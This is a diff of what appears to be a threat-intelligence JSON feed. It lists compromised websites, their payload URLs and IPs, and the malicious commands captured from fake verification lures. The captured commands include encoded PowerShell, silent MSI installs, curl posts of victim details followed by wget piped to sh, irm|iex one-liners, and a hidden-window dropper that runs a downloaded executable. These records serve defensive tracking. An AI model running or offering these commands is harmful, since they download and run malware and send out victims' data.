@@ -1,5 +1,61 @@
 [
   {
+    "UrlDomain": "theaffluentempire.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "160.153.0.76"
+    ],
+    "Related": [],
+    "Payload": "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxo5byjt15pe0omln1hv5gd8",
+    "ScannedAt": "2026-12-15T03:32:51.315000+00:00"
+  },
+  {
+    "UrlDomain": "exponent.com.sg",
+    "DeliveryUrl": [
+      "1trues.com"
+    ],
+    "PayloadUrl": [
+      "https://1trues.com/x"
+    ],
+    "IP": [
+      "43.245.109.99"
+    ],
+    "Related": [],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://1trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://1trues.com/x"
+    ],
+    "ReportId": "cmxo4jjhc15i40omlal9rmes4",
+    "ScannedAt": "2026-12-15T03:10:45.431000+00:00"
+  },
+  {
+    "UrlDomain": "igm.mat.br",
+    "DeliveryUrl": [
+      "1trues.com"
+    ],
+    "PayloadUrl": [
+      "https://1trues.com/x"
+    ],
+    "IP": [
+      "188.114.96.0"
+    ],
+    "Related": [
+      {
+        "Value": "https://images.unsplash.com/photo-1448932223592-d1fc686e76ea?ixid=m3w0mzuxnjf8mhwxfhnlyxjjahwxmnx8b25saw5ljtiwzwr1y2f0aw9ufgvufdb8fhx8mtc1mzk4ntq5nxww&amp;ixlib=rb-4.1.0&amp;orientation=landscape?fit=crop&amp;crop=entropy%2cfaces&amp;auto=format%2ccompress&amp;w=1280",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://1trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://1trues.com/x"
+    ],
+    "ReportId": "cmxo4h17m15he0omlct1dlqay",
+    "ScannedAt": "2026-12-15T03:08:48.425000+00:00"
+  },
+  {
     "UrlDomain": "thetravelinggolfdiva.com",
     "DeliveryUrl": [],
     "PayloadUrl": [
@@ -41040,247 +41096,5 @@
     ],
     "ReportId": "cmwhac1n40r380omlnr9s3yrd",
     "ScannedAt": "2026-11-15T03:38:47.820000+00:00"
-  },
-  {
-    "UrlDomain": "ammediterrania.com",
-    "DeliveryUrl": [
-      "browse-cloud.codes",
-      "script.google.com",
-      "script-six-tawny.vercel.app"
-    ],
-    "PayloadUrl": [
-      "https://script-six-tawny.vercel.app/lin",
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://script-six-tawny.vercel.app/win",
-      "https://script-six-tawny.vercel.app/mac"
-    ],
-    "IP": [
-      "188.114.97.0"
-    ],
-    "Related": [],
-    "Payload": "curl -sL -d \"id=ad254d11-9f56-4c8a-8536-62dfda068e73&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fammediterrania[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-11-15T03%3A36%3A08.314Z&lastShellAt=2026-11-15T03%3A36%3A08.314Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
-    "ResolvedDownloadUrl": [
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://script-six-tawny.vercel.app/lin"
-    ],
-    "ReportId": "cmwhaaeyg0r2f0omlpwq6bxnr",
-    "ScannedAt": "2026-11-15T03:37:31.760000+00:00"
-  },
-  {
-    "UrlDomain": "ecosustentaengenharia.com.br",
-    "DeliveryUrl": [
-      "github.pw"
-    ],
-    "PayloadUrl": [
-      "https://github.pw/click/6c44499725d553a1"
-    ],
-    "IP": [
-      "216.172.172.209"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://github[.]pw/click/6c44499725d553a1')|iex",
-    "ResolvedDownloadUrl": [
-      "https://github.pw/click/6c44499725d553a1"
-    ],
-    "ReportId": "cmwha7m190r1q0oml7wq3r1hy",
-    "ScannedAt": "2026-11-15T03:35:20.957000+00:00"
-  },
-  {
-    "UrlDomain": "www.escritoriojca.com.br",
-    "DeliveryUrl": [
-      "browse-cloud.codes",
-      "script.google.com",
-      "script-six-tawny.vercel.app",
-      "2fwww.escritoriojca.com"
-    ],
-    "PayloadUrl": [
-      "https://script-six-tawny.vercel.app/lin",
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://script-six-tawny.vercel.app/win",
-      "https://script-six-tawny.vercel.app/mac"
-    ],
-    "IP": [
-      "50.116.87.138"
-    ],
-    "Related": [
-      {
-        "Value": "https://casinowis.com/best-1-min-deposit-casinos",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "curl -sL -d \"id=ca34d11d-9f63-4588-84e5-3eff1adb34ce&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fwww[.]escritoriojca[.]com[.]br%2F&os=Linux%20x86_64&lastVisitAt=2026-11-15T03%3A33%3A09.285Z&lastShellAt=2026-11-15T03%3A33%3A09.285Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
-    "ResolvedDownloadUrl": [
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://script-six-tawny.vercel.app/lin"
-    ],
-    "ReportId": "cmwha6n200r0k0oml79vcxbid",
-    "ScannedAt": "2026-11-15T03:34:35.644000+00:00"
-  },
-  {
-    "UrlDomain": "faizertraders.com",
-    "DeliveryUrl": [
-      "browse-cloud.codes",
-      "script.google.com",
-      "claude-flare-verification.vercel.app"
-    ],
-    "PayloadUrl": [
-      "https://claude-flare-verification.vercel.app/lin",
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://claude-flare-verification.vercel.app/win",
-      "https://claude-flare-verification.vercel.app/mac"
-    ],
-    "IP": [
-      "91.108.101.102"
-    ],
-    "Related": [],
-    "Payload": "curl -sL -d \"id=8483c18e-0d34-477d-a69f-39c2685acc7d&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Ffaizertraders[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-11-15T03%3A27%3A30.836Z&lastShellAt=2026-11-15T03%3A27%3A30.836Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://claude-flare-verification[.]vercel[.]app/lin' -L | sh",
-    "ResolvedDownloadUrl": [
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://claude-flare-verification.vercel.app/lin"
-    ],
-    "ReportId": "cmwh9zbji0qsf0omly5l7mevq",
-    "ScannedAt": "2026-11-15T03:28:54.109000+00:00"
-  },
-  {
-    "UrlDomain": "achadinhosofertas.com",
-    "DeliveryUrl": [
-      "browse-cloud.codes",
-      "script.google.com",
-      "claude-flare-verification.vercel.app"
-    ],
-    "PayloadUrl": [
-      "https://claude-flare-verification.vercel.app/lin",
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://claude-flare-verification.vercel.app/win",
-      "https://claude-flare-verification.vercel.app/mac"
-    ],
-    "IP": [
-      "162.241.203.86"
-    ],
-    "Related": [],
-    "Payload": "curl -sL -d \"id=472a1878-340d-4637-a873-0423fb4293af&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fachadinhosofertas[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-11-15T03%3A24%3A22.196Z&lastShellAt=2026-11-15T03%3A24%3A22.196Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://claude-flare-verification[.]vercel[.]app/lin' -L | sh",
-    "ResolvedDownloadUrl": [
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://claude-flare-verification.vercel.app/lin"
-    ],
-    "ReportId": "cmwh9v9pi0qrl0omlv4pbinuy",
-    "ScannedAt": "2026-11-15T03:25:45.167000+00:00"
-  },
-  {
-    "UrlDomain": "desrecettesfaciles.com",
-    "DeliveryUrl": [
-      "browse-cloud.codes",
-      "script.google.com",
-      "claude-flare-verification.vercel.app"
-    ],
-    "PayloadUrl": [
-      "https://claude-flare-verification.vercel.app/lin",
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://claude-flare-verification.vercel.app/win",
-      "https://claude-flare-verification.vercel.app/mac"
-    ],
-    "IP": [
-      "77.37.83.23"
-    ],
-    "Related": [],
-    "Payload": "curl -sL -d \"id=9559fe19-51b4-4fcc-9d02-2400bae2d826&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fdesrecettesfaciles[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-11-15T03%3A22%3A23.142Z&lastShellAt=2026-11-15T03%3A22%3A23.142Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://claude-flare-verification[.]vercel[.]app/lin' -L | sh",
-    "ResolvedDownloadUrl": [
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://claude-flare-verification.vercel.app/lin"
-    ],
-    "ReportId": "cmwh9sq3h0qmz0omla5uwnjm3",
-    "ScannedAt": "2026-11-15T03:23:46.316000+00:00"
-  },
-  {
-    "UrlDomain": "martinworster.co.uk",
-    "DeliveryUrl": [
-      "frclau.com"
-    ],
-    "PayloadUrl": [
-      "https://frclau.com/eoN"
-    ],
-    "IP": [
-      "188.114.96.0"
-    ],
-    "Related": [],
-    "Payload": "$url = \"https://frclau[.]com/eoN\";\n$filename = \"Boost Note.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"zN3HyHJT.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
-    "ResolvedDownloadUrl": [
-      "https://frclau.com/eoN"
-    ],
-    "ReportId": "cmwh9nuke0qe30oml6tbk0se8",
-    "ScannedAt": "2026-11-15T03:19:58.891000+00:00"
-  },
-  {
-    "UrlDomain": "maltepe-haber.xyz",
-    "DeliveryUrl": [
-      "frclau.com"
-    ],
-    "PayloadUrl": [
-      "https://frclau.com/eoN"
-    ],
-    "IP": [
-      "188.114.97.0"
-    ],
-    "Related": [
-      {
-        "Value": "https://frclau.com/ca.js",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "$url = \"https://frclau[.]com/eoN\";\n$filename = \"Boost Note.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"zN3HyHJT.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
-    "ResolvedDownloadUrl": [
-      "https://frclau.com/eoN"
-    ],
-    "ReportId": "cmwh9nozg0qd60oml0fnpuhy7",
-    "ScannedAt": "2026-11-15T03:19:51.677000+00:00"
-  },
-  {
-    "UrlDomain": "kayapinar-haber.com.tr",
-    "DeliveryUrl": [
-      "frclau.com"
-    ],
-    "PayloadUrl": [
-      "https://frclau.com/eoN"
-    ],
-    "IP": [
-      "104.21.21.246"
-    ],
-    "Related": [
-      {
-        "Value": "https://frclau.com/ca.js",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "$url = \"https://frclau[.]com/eoN\";\n$filename = \"Boost Note.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"zN3HyHJT.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
-    "ResolvedDownloadUrl": [
-      "https://frclau.com/eoN"
-    ],
-    "ReportId": "cmwh9nfu30qce0oml74xfn289",
-    "ScannedAt": "2026-11-15T03:19:39.750000+00:00"
-  },
-  {
-    "UrlDomain": "bananaexcursions.com",
-    "DeliveryUrl": [
-      "browse-cloud.codes",
-      "script.google.com",
-      "claude-flare-verification.vercel.app"
-    ],
-    "PayloadUrl": [
-      "https://claude-flare-verification.vercel.app/lin",
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://claude-flare-verification.vercel.app/win",
-      "https://claude-flare-verification.vercel.app/mac"
-    ],
-    "IP": [
-      "145.14.156.49"
-    ],
-    "Related": [],
-    "Payload": "curl -sL -d \"id=c0fc2b25-8ccf-4875-ab44-fb9ceb7ad2c3&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fbananaexcursions[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-11-15T03%3A09%3A49.351Z&lastShellAt=2026-11-15T03%3A09%3A49.351Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://claude-flare-verification[.]vercel[.]app/lin' -L | sh",
-    "ResolvedDownloadUrl": [
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://claude-flare-verification.vercel.app/lin"
-    ],
-    "ReportId": "cmwh9cl1t0pv80omltzym1oqw",
-    "ScannedAt": "2026-11-15T03:11:13.345000+00:00"
   }
 ]
